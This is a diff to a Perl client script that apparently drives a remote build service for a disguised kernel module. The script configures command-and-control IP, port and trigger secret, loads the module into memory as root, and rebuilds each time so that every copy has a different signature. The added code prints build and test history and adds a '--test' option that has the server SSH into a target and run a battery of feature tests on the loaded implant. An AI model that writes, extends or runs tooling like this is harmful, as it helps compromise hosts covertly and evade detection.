@@ -69,24 +69,39 @@ eval { require Digest::SHA; $sha256_fn = sub { Digest::SHA::sha256_hex($_[0]) };
 
 # ── argument parsing ─────────────────────────────────────────────────────────
 my %opt = (
-    server  => '',
-    token   => $ENV{CS_TOKEN} // '',
-    'c2-ip' => '',
+    server    => '',
+    token     => $ENV{CS_TOKEN} // '',
+    'c2-ip'   => '',
     'c2-port' => '8443',
-    name    => 'net_core_helper',
-    secret  => $ENV{TRIGGER_SECRET} // '',
-    timeout => 900,
-    out     => '',
-    headers => 0,
+    name      => 'net_core_helper',
+    secret    => $ENV{TRIGGER_SECRET} // '',
+    timeout   => 900,
+    out       => '',
+    headers   => 0,
+    # test: after loading, POST /test/<kver> to run battery.sh on target
+    test      => 0,          # --test: trigger battery test after load
+    'ssh-host'=> '',         # target VM for battery test (default: build server)
+    'ssh-user'=> 'lab',
+    'ssh-key' => '',
+    'ssh-port'=> 22,
 );
 while (@ARGV) {
     my $k = shift @ARGV;
     $k =~ s/^--//;
-    if ($k eq 'headers') { $opt{headers} = 1; next }
+    if ($k eq 'headers' || $k eq 'test') { $opt{$k} = 1; next }
     $opt{$k} = shift @ARGV;
 }
 die "[x] --server required\n" unless $opt{server};
 die "[x] must run as root for memload\n" if !$opt{out} && $> != 0;
+
+# ── helpers ───────────────────────────────────────────────────────────────────
+sub _fmt_age {
+    my ($s) = @_;
+    return $s < 60      ? "${s}s"
+         : $s < 3600    ? int($s/60)."m"
+         : $s < 86400   ? int($s/3600)."h"
+         : int($s/86400)."d";
+}
 
 # ── http helper ──────────────────────────────────────────────────────────────
 sub http_request {
@@ -280,11 +295,33 @@ if ($opt{headers}) {
     }
 }
 
-# submit build
+# submit build — always fresh (no cache; every build = new keys = different signature)
 my %cfg = (MODULE_NAME => $opt{name});
 $cfg{C2_IP}         = $opt{'c2-ip'}   if $opt{'c2-ip'};
 $cfg{C2_PORT}       = $opt{'c2-port'} if $opt{'c2-port'};
 $cfg{TRIGGER_SECRET} = $opt{secret}   if $opt{secret};
+
+# Show build/test history for this kernel (informational only — always rebuild for fresh keys)
+{
+    my ($hst, $hist) = api_json('GET', "$opt{server}/status/$info->{kernel}");
+    if ($hst == 200 && $hist->{build_count}) {
+        my $bc   = $hist->{build_count};
+        my $lt   = $hist->{builds} ? $hist->{builds}[-1]{t} : 0;
+        my $age  = $lt ? _fmt_age(time() - $lt) : '?';
+        my $test_info = '';
+        if ($hist->{last_test} && defined $hist->{last_test}{pass}) {
+            my $tp = $hist->{last_test}{pass};
+            my $tt = $hist->{last_test}{total} // '?';
+            my $ta = _fmt_age(time() - ($hist->{last_test}{t} // 0));
+            $test_info = ", last tested $tp/$tt ($ta)";
+        }
+        printf "[i] %s: built %d time(s), last %s ago%s\n",
+            $info->{kernel}, $bc, $age, $test_info;
+        printf "[i] building fresh — new keys = different signature each time\n";
+    } else {
+        printf "[i] %s: first build\n", $info->{kernel};
+    }
+}
 
 print "[*] submitting build for $info->{kernel}…\n";
 my ($st, $res) = api_json('POST', "$opt{server}/build",
@@ -342,5 +379,30 @@ if ($opt{out}) {
         my $name = POSIX::strerror($err) // "errno $err";
         print "[x] memload failed: $name\n";
         exit 1;
+    }
+}
+
+# ── optional battery test ─────────────────────────────────────────────────────
+# --test: POST /test/<kver> to compile_service which SSHes to target and runs
+# battery.sh. Use when you want to verify all 17 features after loading.
+if ($opt{test}) {
+    my $test_host = $opt{'ssh-host'} || do {
+        # default: test on this machine (most common: deploy + test same target)
+        my $h = `hostname -I 2>/dev/null | awk '{print \$1}'`; chomp $h; $h;
+    };
+    printf "[*] triggering battery test on %s…\n", $test_host;
+    my %tbody = (
+        ssh_host => $test_host,
+        ssh_user => $opt{'ssh-user'},
+        ssh_port => $opt{'ssh-port'} + 0,
+    );
+    $tbody{ssh_key} = $opt{'ssh-key'} if $opt{'ssh-key'};
+    my ($tst, $tres) = api_json('POST',
+        "$opt{server}/test/$info->{kernel}", \%tbody);
+    if ($tst == 202) {
+        printf "[i] test running (id %s) — poll: GET %s/status/%s\n",
+            $tres->{test_id}//'?', $opt{server}, $info->{kernel};
+    } else {
+        printf "[!] test trigger failed: %d\n", $tst;
     }
 }
